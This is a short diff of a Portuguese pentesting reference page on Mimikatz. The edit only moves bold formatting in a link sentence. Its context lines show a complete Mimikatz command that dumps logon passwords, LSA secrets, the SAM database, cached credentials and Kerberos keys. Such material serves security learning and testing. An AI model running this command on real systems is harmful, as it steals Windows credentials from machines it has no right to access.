@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Descubra outras coisas que o Mimikatz pode fazer** [**nesta página**](credentials-mimikatz.md).
+**Descubra outras coisas que o Mimikatz pode fazer nesta** [**página**](credentials-mimikatz.md).
 
 ### Invoke-Mimikatz
 
